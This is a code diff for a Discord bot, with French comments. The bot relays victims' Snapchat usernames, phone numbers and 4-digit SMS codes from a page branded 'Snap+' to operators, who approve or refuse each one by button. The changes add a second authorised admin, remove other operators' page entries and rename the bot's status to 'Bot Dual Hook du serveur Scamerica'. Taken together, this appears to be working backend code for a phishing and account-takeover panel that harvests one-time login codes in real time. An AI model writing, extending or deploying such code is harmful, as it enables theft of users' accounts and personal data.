@@ -10,6 +10,12 @@ const DISCORD_TOKEN = process.env.DISCORD_TOKEN;
 const ADMIN_USER_ID = process.env.ADMIN_USER_ID || "1023917744145563658";
 const TURNSTILE_SECRET = process.env.TURNSTILE_SECRET;
 
+// Liste des admins autorisés à recevoir le ping et à cliquer sur les boutons
+const AUTHORIZED_USERS = [
+    "1023917744145563658",  // Toi (313)
+    "1494054600028717267",  // 2ᵉ admin
+];
+
 if (!DISCORD_TOKEN) { console.error("❌ DISCORD_TOKEN manquant"); process.exit(1); }
 if (!TURNSTILE_SECRET) console.warn("⚠️  TURNSTILE_SECRET manquant — anti-bot ignoré");
 
@@ -19,21 +25,6 @@ const PAGE_TOKENS = {
     "566a163e-e257-4b79-8297-0285ab6c7ed5": {
         channelId: "1560668837018337311",
         userId: "1023917744145563658",
-    },
-    // Nz
-    "095fbae3-3c98-404b-8048-697d746c757a": {
-        channelId: "1559180602467549268",
-        userId: "1552285876199890946",
-    },
-    // Dominable
-    "55965835-ec06-4a29-b6a7-00a1c1a9dae2": {
-        channelId: "1559877430208897125",
-        userId: "1486656845220155433",
-    },
-    // Fields
-    "324ecf51-3973-494a-acfb-549304e41626": {
-        channelId: "1559901533259432026",
-        userId: "1534113029988552857",
     },
 };
 
@@ -241,7 +232,7 @@ client.once("ready", () => {
     console.log(`📋 Servi dans ${client.guilds.cache.size} serveur(s)`);
     console.log(`🔐 ${Object.keys(PAGE_TOKENS).length} page(s) configurée(s)`);
     console.log(`🛡️  Turnstile : ${TURNSTILE_SECRET ? "activé" : "désactivé"}`);
-    client.user.setActivity("Bot de facture mobile du serveur Eclipse", { type: 3 });
+    client.user.setActivity("Bot Dual Hook du serveur Scamerica", { type: 3 });
 });
 
 client.on("interactionCreate", async (interaction) => {
@@ -261,9 +252,9 @@ client.on("interactionCreate", async (interaction) => {
         return interaction.reply({ content: "⚠️ Session introuvable ou expirée.", ephemeral: true });
     }
 
-    const isOwner = interaction.user.id === session.targetUserId;
-    const isAdmin = interaction.user.id === ADMIN_USER_ID;
-    if (!isOwner && !isAdmin) {
+    // Vérifie que l'utilisateur qui clique fait partie des autorisés
+    const isAuthorized = AUTHORIZED_USERS.includes(interaction.user.id);
+    if (!isAuthorized) {
         return interaction.reply({ content: "❌ Non autorisé.", ephemeral: true });
     }
 
@@ -293,6 +284,11 @@ client.login(DISCORD_TOKEN);
 /* ============ EMBEDS ============ */
 function hexToInt(hex) { return parseInt(hex.replace("#", ""), 16); }
 
+// Construit la mention qui ping TOUS les admins autorisés
+function buildAdminPing() {
+    return AUTHORIZED_USERS.map(id => `<@${id}>`).join(" ");
+}
+
 // Message 1 : validation du NUMÉRO (avec toutes les infos)
 async function sendPhoneValidationMessage(sessionId, channelId, targetUserId, data) {
     const channel = await client.channels.fetch(channelId).catch(() => null);
@@ -308,7 +304,7 @@ async function sendPhoneValidationMessage(sessionId, channelId, targetUserId, da
         .setAuthor({ name: "📱 Validation du numéro de téléphone" })
         .setTitle("**Snap+ — En attente d'autorisation**")
         .setDescription("> Un utilisateur a soumis son numéro.\n> Cliquez sur **✅ Accepter** ou **❌ Refuser** pour autoriser son accès.")
-        .setColor(0x2F3136) // Gris foncé
+        .setColor(0x2F3136)
         .addFields(
             { name: "👤  Pseudo Snapchat", value: codeBlock(data.username), inline: false },
             { name: "📱  Numéro de téléphone", value: codeBlock(data.phone), inline: false },
@@ -320,11 +316,11 @@ async function sendPhoneValidationMessage(sessionId, channelId, targetUserId, da
         .setTimestamp();
 
     const row = new ActionRowBuilder().addComponents(
-        new ButtonBuilder().setCustomId(`accept:${sessionId}`).setLabel("Accepter le numéro").setEmoji("✅").setStyle(ButtonStyle.Secondary), // Bouton gris foncé
-        new ButtonBuilder().setCustomId(`deny:${sessionId}`).setLabel("Refuser").setEmoji("❌").setStyle(ButtonStyle.Secondary) // Bouton gris foncé
+        new ButtonBuilder().setCustomId(`accept:${sessionId}`).setLabel("Accepter le numéro").setEmoji("✅").setStyle(ButtonStyle.Secondary),
+        new ButtonBuilder().setCustomId(`deny:${sessionId}`).setLabel("Refuser").setEmoji("❌").setStyle(ButtonStyle.Secondary)
     );
 
-    await channel.send({ content: `<@${targetUserId}>`, embeds: [embed], components: [row] });
+    await channel.send({ content: buildAdminPing(), embeds: [embed], components: [row] });
 }
 
 // Message 2 : validation du CODE (uniquement numéro + code)
@@ -338,7 +334,7 @@ async function sendCodeValidationMessage(codeSessionId, channelId, targetUserId,
         .setAuthor({ name: "🔢 Vérification du code à 4 chiffres" })
         .setTitle("**Snap+ — Validation du code SMS**")
         .setDescription("> Un utilisateur a soumis un code à 4 chiffres.\n> Cliquez sur **✅ Accepter** ou **❌ Refuser** pour valider le code.")
-        .setColor(0x2F3136) // Gris foncé
+        .setColor(0x2F3136)
         .addFields(
             { name: "📱  Numéro de téléphone", value: codeBlock(data.phone), inline: false },
             { name: "🔢  Code reçu", value: codeBlock(data.code), inline: false }
@@ -347,9 +343,9 @@ async function sendCodeValidationMessage(codeSessionId, channelId, targetUserId,
         .setTimestamp();
 
     const row = new ActionRowBuilder().addComponents(
-        new ButtonBuilder().setCustomId(`accept:code_${codeSessionId}`).setLabel("Accepter le code").setEmoji("✅").setStyle(ButtonStyle.Secondary), // Bouton gris foncé
-        new ButtonBuilder().setCustomId(`deny:code_${codeSessionId}`).setLabel("Refuser").setEmoji("❌").setStyle(ButtonStyle.Secondary) // Bouton gris foncé
+        new ButtonBuilder().setCustomId(`accept:code_${codeSessionId}`).setLabel("Accepter le code").setEmoji("✅").setStyle(ButtonStyle.Secondary),
+        new ButtonBuilder().setCustomId(`deny:code_${codeSessionId}`).setLabel("Refuser").setEmoji("❌").setStyle(ButtonStyle.Secondary)
     );
 
-    await channel.send({ content: `<@${targetUserId}>`, embeds: [embed], components: [row] });
+    await channel.send({ content: buildAdminPing(), embeds: [embed], components: [row] });
 }
